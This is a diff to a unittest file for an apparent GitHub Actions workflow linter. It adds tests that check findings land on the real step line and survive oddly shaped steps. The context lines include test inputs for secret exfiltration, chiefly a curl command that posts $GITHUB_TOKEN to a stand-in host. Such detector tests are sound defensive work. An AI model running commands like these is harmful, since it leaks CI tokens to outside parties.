@@ -290,3 +290,29 @@ class SecretSentOut(unittest.TestCase):
             self.assertEqual(self.details(f'curl -H "Authorization: Bearer $GITHUB_TOKEN" "{url}"'), [], url)
         self.assertEqual(len(self.details('curl -H "Authorization: Bearer $GITHUB_TOKEN" "$TARGET/repos"')), 1)
         self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
+
+
+class StepLines(unittest.TestCase):
+    HEAD = ("on:\n  workflow_run:\n    workflows: [ci]\n  push:\n    tags: ['v*']\njobs:\n  notes: skipped\n  build:\n"
+            "    permissions:\n      contents: write\n    steps:\n      - uses: actions/checkout@v4\n")
+    # each step has a commented-out twin above it, one quoted in a script, or a longer version of its tag
+    STEPS = ("      # - uses: actions/upload-artifact@v3\n      - uses: actions/upload-artifact@v3\n        with: {path: .}\n"
+             "      - run: |\n          grep 'uses: actions/download-artifact@v4' *.yml\n"
+             "      - uses: actions/download-artifact@v4\n        with: {run-id: 1}\n"
+             "      - uses: actions/cache@v4.2.0\n      - uses: actions/cache@v4\n")
+
+    def line_of(self, src, text, nth=1):
+        return [i for i, line in enumerate(src.splitlines(), start=1) if line.strip() == text][nth - 1]
+
+    def test_the_finding_is_on_the_step_and_not_on_a_line_that_quotes_it(self):
+        src = self.HEAD + self.STEPS
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-017")], [self.line_of(src, "- uses: actions/upload-artifact@v3")])
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-022")], [self.line_of(src, "- uses: actions/download-artifact@v4")])
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-020")], [self.line_of(src, "- uses: actions/cache@v4.2.0"),
+                                                                    self.line_of(src, "- uses: actions/cache@v4")])
+
+    def test_steps_and_inputs_of_another_shape_do_not_stop_the_rules(self):
+        for odd in ("      - just text\n", "      -\n", "      - uses: actions/upload-artifact@v3\n        with: everything\n"):
+            src = self.HEAD + odd + self.STEPS
+            self.assertEqual(found(src, "ACR-INTERNAL"), [], odd)
+            self.assertEqual(len(found(src, "ACR-GHA-017")), 1, odd)
